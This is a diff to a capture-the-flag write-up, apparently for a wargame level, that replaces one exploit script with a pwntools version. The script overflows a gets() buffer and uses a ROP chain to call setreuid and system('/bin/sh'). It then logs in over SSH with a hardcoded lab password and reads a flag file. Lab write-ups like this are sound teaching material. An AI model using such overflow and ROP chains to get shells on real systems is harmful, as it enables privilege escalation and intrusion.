@@ -71,51 +71,39 @@ system("/bin/sh")      ; shell
 
 ## 4. Exploit
 
+Delivery is **pwntools + SSH, single-shot**, with the libc addresses **hardcoded**
+(ASLR off, resolved once — same libc as level04–level10). `gets()` stops at `0x0a`, so
+every byte stays newline-free. `"JOB:"` passes `validate_job`.
+
 ```python
-#!/usr/bin/env python3
-# gets(msg[128]) overflow, offset 136 -> ret2libc setreuid+system
-import struct
-LIBC_PATH = "/lib/x86_64-linux-gnu/libc.so.6"
-LIBC_BASE = 0x7ffff7c00000   # gdb "info proc mappings"
-BAD_BYTES = (0x0a,)          # gets() stops at '\n'
-TARGET_UID = 1020
+import time
+from pwn import *
+context.clear(arch='amd64', os='linux')
 
-def p64(v): return struct.pack("<Q", v)
-def has_bad(a): return any(b in p64(a) for b in BAD_BYTES)
-def find_safe_gadget(data, pattern, base):
-    i = 0
-    while True:
-        i = data.find(pattern, i+1)
-        if i == -1: raise RuntimeError("no safe gadget")
-        if not has_bad(base+i): return base+i
+RDI_GADGET = 0x7ffff7d0f84b   # pop rdi ; ret
+RSI_GADGET = 0x7ffff7d10b3d   # pop rsi ; ret
+SETREUID   = 0x7ffff7d27330
+SYSTEM     = 0x7ffff7c58750
+BIN_SH     = 0x7ffff7dcc42f   # "/bin/sh"
+UID, OFFSET = 1020, 136
 
-libc = open(LIBC_PATH, "rb").read()
-POP_RDI  = LIBC_BASE + 0x10f78b
-POP_RSI  = find_safe_gadget(libc, b"\x5e\xc3", LIBC_BASE)
-SETREUID = LIBC_BASE + 0x1270d0
-SYSTEM   = LIBC_BASE + 0x058750
-BIN_SH   = LIBC_BASE + 0x1cb42f
+chain  = p64(RDI_GADGET) + p64(UID) + p64(RSI_GADGET) + p64(UID) + p64(SETREUID)
+chain += p64(RDI_GADGET) + p64(BIN_SH) + p64(SYSTEM)
+payload = b'JOB:' + b'A'*(OFFSET-4) + chain
 
-payload  = b"JOB:" + b"A"*(128-4) + b"B"*8    # fills msg + saved rbp
-payload += p64(POP_RDI) + p64(TARGET_UID)
-payload += p64(POP_RSI) + p64(TARGET_UID)
-payload += p64(SETREUID)
-payload += p64(POP_RDI) + p64(BIN_SH)
-payload += p64(SYSTEM)
-import sys; sys.stdout.buffer.write(payload + b"\n")
-```
-
-```bash
-# launch.sh : feed commands to the shell (prevents the pipe-EOF death)
-(python3 exploit.py; echo "id; cat /home/flag03/.pass; echo '=== DONE ==='") | /home/level03/armitage
+shell = ssh(host='localhost', user='level03', port=4242,
+            password='qeplvibynup98phqb312dkvhtpdkklac')
+io = shell.process(['/home/level03/armitage'], env={})
+io.sendline(payload)
+time.sleep(0.3)                     # let system()'s shell come up
+io.sendline(b'cat /home/flag03/.pass; exit')
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 **Result:**
 ```
 uid=1020(flag03) gid=1006(level03) ...
 8c33zqo7hytqnsx9h3nb4juf3rdjbd80
-=== DONE ===
-Segmentation fault (core dumped)   <- tail after the flag. Harmless.
 ```
 
 ---
